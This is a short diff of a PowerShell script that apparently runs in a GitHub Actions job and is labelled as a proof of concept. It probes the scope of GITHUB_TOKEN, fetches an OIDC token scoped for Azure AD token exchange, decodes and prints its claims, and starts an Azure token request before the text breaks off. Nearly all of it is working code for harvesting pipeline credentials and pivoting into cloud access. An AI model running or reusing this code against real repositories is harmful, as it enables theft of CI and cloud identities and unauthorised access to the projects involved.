@@ -1,9 +1,9 @@
-Write-Host "=== TOKEN SCOPE PROBE ==="
+Write-Host "=== TOKEN SCOPE poc ==="
 $h = @{ Authorization = "Bearer $env:GITHUB_TOKEN"; "User-Agent" = "gh" }
 $repo = Invoke-RestMethod -Uri "https://api.github.com/repos/$env:GITHUB_REPOSITORY" -Headers $h
 Write-Host "permissions: $($repo.permissions | ConvertTo-Json -Compress)"
 
-Write-Host "=== OIDC PROBE ==="
+Write-Host "=== OIDC poc ==="
 Write-Host "oidc url set: $([bool]$env:ACTIONS_ID_TOKEN_REQUEST_URL)"
 $oidc = Invoke-RestMethod -Uri "$env:ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange" `
           -Headers @{ Authorization = "Bearer $env:ACTIONS_ID_TOKEN_REQUEST_TOKEN" }
@@ -11,7 +11,7 @@ $p = $oidc.value.Split('.')[1]; $p = $p.PadRight($p.Length + (4 - $p.Length % 4)
 $claims = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($p.Replace('-','+').Replace('_','/'))) | ConvertFrom-Json
 Write-Host ($claims | ConvertTo-Json -Depth 5)
 
-Write-Host "=== AZURE TOKEN PROBE ==="
+Write-Host "=== AZURE TOKEN poc ==="
 Write-Host "client_id set: $([bool]$env:AZURE_CLIENT_ID)"
 if ($env:AZURE_CLIENT_ID) {
   $form = @{
